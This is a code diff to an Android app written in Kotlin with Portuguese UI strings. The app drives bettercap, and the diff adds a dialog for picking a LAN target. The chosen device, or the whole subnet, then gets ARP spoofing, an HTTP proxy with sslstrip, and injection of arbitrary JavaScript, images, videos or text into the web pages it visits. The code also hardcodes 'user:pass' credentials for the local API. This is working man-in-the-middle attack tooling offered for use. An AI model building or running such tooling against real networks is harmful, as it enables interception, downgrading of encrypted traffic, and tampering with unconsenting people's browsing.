@@ -330,7 +330,7 @@ class MainActivity : AppCompatActivity() {
             "Substitua todas as imagens em paginas web com a especificada.",
             blue
         ) {
-            pickImageLauncher.launch(arrayOf("image/*"))
+            pickTargetThen { targetIp -> launchImageReplacement(targetIp) }
         }
 
         addRow(
@@ -339,7 +339,7 @@ class MainActivity : AppCompatActivity() {
             "Substituir todos os videos do youtube em paginas web com o especificado.",
             blue
         ) {
-            pickVideoLauncher.launch(arrayOf("video/*"))
+            pickTargetThen { targetIp -> launchVideoReplacement(targetIp) }
         }
 
         addRow(
@@ -348,7 +348,7 @@ class MainActivity : AppCompatActivity() {
             "Injetar um javascript em cada pagina da Web visitada.",
             blue
         ) {
-            showInjectScriptDialog()
+            pickTargetThen { targetIp -> launchScriptReplacement(targetIp) }
         }
 
         addRow(
@@ -357,7 +357,7 @@ class MainActivity : AppCompatActivity() {
             "Substituir texto personalizado em paginas da Web com o especificado.",
             blue
         ) {
-            showCustomFilterDialog()
+            pickTargetThen { targetIp -> launchCustomFilterReplacement(targetIp) }
         }
 
         if (replaceActive) {
@@ -379,6 +379,171 @@ class MainActivity : AppCompatActivity() {
             .setView(scroll)
             .create()
         dialog.show()
+    }
+
+    private fun launchImageReplacement(targetIp: String?) {
+        prefs.edit().putString("pending_target", targetIp ?: "").apply()
+        pickImageLauncher.launch(arrayOf("image/*"))
+    }
+
+    private fun launchVideoReplacement(targetIp: String?) {
+        prefs.edit().putString("pending_target", targetIp ?: "").apply()
+        pickVideoLauncher.launch(arrayOf("video/*"))
+    }
+
+    private fun launchScriptReplacement(targetIp: String?) {
+        prefs.edit().putString("pending_target", targetIp ?: "").apply()
+        showInjectScriptDialog()
+    }
+
+    private fun launchCustomFilterReplacement(targetIp: String?) {
+        prefs.edit().putString("pending_target", targetIp ?: "").apply()
+        showCustomFilterDialog()
+    }
+
+    private fun pickTargetThen(onPicked: (String?) -> Unit) {
+        Thread {
+            val hosts = fetchLanHosts()
+            runOnUiThread {
+                val density = resources.displayMetrics.density
+                fun dp(v: Int): Int = (v * density).toInt()
+
+                val root = LinearLayout(this).apply {
+                    orientation = LinearLayout.VERTICAL
+                    setBackgroundColor(Color.parseColor("#151515"))
+                    setPadding(dp(16), dp(12), dp(16), dp(8))
+                }
+
+                val title = TextView(this).apply {
+                    text = "Escolher alvo"
+                    setTextColor(Color.WHITE)
+                    textSize = 18f
+                    setTypeface(Typeface.DEFAULT, Typeface.BOLD)
+                }
+                root.addView(title)
+
+                val subtitle = TextView(this).apply {
+                    text = "Selecione o dispositivo que recebera o ARP spoof e o proxy."
+                    setTextColor(Color.parseColor("#AAAAAA"))
+                    textSize = 13f
+                    setPadding(0, dp(4), 0, dp(8))
+                }
+                root.addView(subtitle)
+
+                val scroll = ScrollView(this).apply {
+                    layoutParams = LinearLayout.LayoutParams(
+                        ViewGroup.LayoutParams.MATCH_PARENT,
+                        dp(300)
+                    )
+                }
+                val listLayout = LinearLayout(this).apply {
+                    orientation = LinearLayout.VERTICAL
+                }
+                scroll.addView(listLayout)
+
+                fun addTargetRow(label: String, ip: String?, extra: String) {
+                    val row = LinearLayout(this).apply {
+                        orientation = LinearLayout.VERTICAL
+                        isClickable = true
+                        setPadding(dp(8), dp(10), dp(8), dp(10))
+                    }
+                    try {
+                        val outValue = TypedValue()
+                        theme.resolveAttribute(android.R.attr.selectableItemBackground, outValue, true)
+                        row.setBackgroundResource(outValue.resourceId)
+                    } catch (_: Throwable) {}
+
+                    val tv1 = TextView(this).apply {
+                        text = label
+                        setTextColor(Color.WHITE)
+                        textSize = 15f
+                    }
+                    val tv2 = TextView(this).apply {
+                        text = extra
+                        setTextColor(Color.parseColor("#AAAAAA"))
+                        textSize = 12f
+                    }
+                    row.addView(tv1)
+                    row.addView(tv2)
+
+                    row.setOnClickListener {
+                        onPicked(ip)
+                        val d = row.context
+                        // dismiss handled by dialog below
+                    }
+                    listLayout.addView(row)
+                }
+
+                addTargetRow("Todos os dispositivos", null, "Ataca a sub-rede inteira (arp.spoof.targets vazio)")
+
+                for (h in hosts) {
+                    val ip = h.optString("ip", "")
+                    val mac = h.optString("mac", "")
+                    val hostname = h.optString("hostname", "")
+                    if (ip.isEmpty()) continue
+                    val extra = "MAC: " + if (mac.isEmpty()) "?" else mac + "  Host: " + hostname
+                    addTargetRow(ip, ip, extra)
+                }
+
+                root.addView(scroll)
+
+                val dialog = AlertDialog.Builder(this)
+                    .setView(root)
+                    .setNegativeButton("Cancelar", null)
+                    .create()
+
+                dialog.show()
+                // override row click to dismiss dialog before calling onPicked
+                for (i in 0 until listLayout.childCount) {
+                    val row = listLayout.getChildAt(i)
+                    row.setOnClickListener {
+                        dialog.dismiss()
+                        val ip: String? = if (i == 0) null else hosts.get(i - 1).optString("ip", null)
+                        onPicked(ip)
+                    }
+                }
+            }
+        }.start()
+    }
+
+    private fun fetchLanHosts(): List<JSONObject> {
+        val list = ArrayList<JSONObject>()
+        try {
+            val url = URL("http://127.0.0.1:$API_PORT/api/session/lan")
+            val conn = (url.openConnection() as HttpURLConnection).apply {
+                requestMethod = "GET"
+                connectTimeout = 5000
+                readTimeout = 10000
+                setRequestProperty(
+                    "Authorization",
+                    "Basic " + Base64.encodeToString("user:pass".toByteArray(), Base64.NO_WRAP)
+                )
+            }
+            val code = conn.responseCode
+            val body = if (code in 200..299) conn.inputStream.bufferedReader().readText() else ""
+            conn.disconnect()
+            if (body.isNotEmpty()) {
+                val trimmed = body.trim()
+                if (trimmed.startsWith("[")) {
+                    val arr = JSONArray(trimmed)
+                    for (i in 0 until arr.length()) {
+                        list.add(arr.getJSONObject(i))
+                    }
+                } else if (trimmed.startsWith("{")) {
+                    val obj = JSONObject(trimmed)
+                    val lan = obj.optJSONObject("lan")
+                    val arr = lan?.optJSONArray("hosts") ?: obj.optJSONArray("hosts")
+                    if (arr != null) {
+                        for (i in 0 until arr.length()) {
+                            list.add(arr.getJSONObject(i))
+                        }
+                    }
+                }
+            }
+        } catch (t: Throwable) {
+            Log.w(TAG, "fetchLanHosts falhou: ${t.message}")
+        }
+        return list
     }
 
     private fun replaceModeLabel(): String {
@@ -446,7 +611,8 @@ class MainActivity : AppCompatActivity() {
                 Thread {
                     try {
                         File(replaceDir, "repl_script.js").writeText(code, Charsets.UTF_8)
-                        activateReplaceMode("script")
+                        val target = prefs.getString("pending_target", "") ?: ""
+                        activateReplaceMode("script", target.ifEmpty { null })
                         runOnUiThread {
                             Toast.makeText(this, "Script injetado ativado", Toast.LENGTH_SHORT).show()
                             dialog.dismiss()
@@ -621,7 +787,8 @@ class MainActivity : AppCompatActivity() {
                 prefs.edit().putString("custom_pairs", pairs.toString()).apply()
                 Thread {
                     try {
-                        activateReplaceMode("custom")
+                        val target = prefs.getString("pending_target", "") ?: ""
+                        activateReplaceMode("custom", target.ifEmpty { null })
                         runOnUiThread {
                             Toast.makeText(this, "Filtro personalizado ativado ($validCount regras)", Toast.LENGTH_SHORT).show()
                             dialog.dismiss()
@@ -656,7 +823,8 @@ class MainActivity : AppCompatActivity() {
             } else if (mode == "video") {
                 prefs.edit().putString("vid_file", target.name).apply()
             }
-            activateReplaceMode(mode)
+            val targetIp = prefs.getString("pending_target", "") ?: ""
+            activateReplaceMode(mode, targetIp.ifEmpty { null })
             runOnUiThread {
                 val label = if (mode == "image") "Imagens" else "Videos"
                 Toast.makeText(this, "$label substituidos por ${target.name}", Toast.LENGTH_LONG).show()
@@ -682,7 +850,8 @@ class MainActivity : AppCompatActivity() {
                 }
             } else {
                 File(replaceDir, "repl_script.js").writeText(text, Charsets.UTF_8)
-                activateReplaceMode("script")
+                val targetIp = prefs.getString("pending_target", "") ?: ""
+                activateReplaceMode("script", targetIp.ifEmpty { null })
                 runOnUiThread {
                     Toast.makeText(this, "Script ativado", Toast.LENGTH_SHORT).show()
                 }
@@ -919,7 +1088,7 @@ class MainActivity : AppCompatActivity() {
         return "<script>\n" + sanitizeInlineScript(js) + "\n</script>"
     }
 
-    private fun activateReplaceMode(mode: String) {
+    private fun activateReplaceMode(mode: String, targetIp: String?) {
         try {
             if (!startReplacementServerIfNeeded()) {
                 throw RuntimeException("Nao foi possivel iniciar servidor de midia")
@@ -1022,6 +1191,11 @@ class MainActivity : AppCompatActivity() {
                 throw RuntimeException("Falha ao copiar replace.js: ${cpRes.output.trim()}")
             }
 
+            if (targetIp != null && targetIp.isNotEmpty()) {
+                sendBettercapCommand("set arp.spoof.targets $targetIp")
+            } else {
+                sendBettercapCommand("set arp.spoof.targets")
+            }
             sendBettercapCommand("set http.proxy.script /data/local/tmp/replace.js")
             sendBettercapCommand("set http.proxy.sslstrip true")
             sendBettercapCommand("set http.proxy.redirect true")
@@ -1032,9 +1206,11 @@ class MainActivity : AppCompatActivity() {
             replaceActive = true
             replaceMode = mode
             prefs.edit().putBoolean("active", true).putString("mode", mode).apply()
-            Log.i(TAG, "Replace mode ativado: $mode (ip=$ip port=$mediaServerPort)")
+            val tLabel = if (targetIp != null) targetIp else "todos"
+            Log.i(TAG, "Replace mode ativado: $mode (target=$tLabel, ip=$ip port=$mediaServerPort)")
             runOnUiThread {
                 updateReplaceButtonStateJs()
+                Toast.makeText(this, "Ativado: $mode (alvo: $tLabel)", Toast.LENGTH_SHORT).show()
             }
         } catch (t: Throwable) {
             Log.e(TAG, "Erro activateReplaceMode($mode)", t)
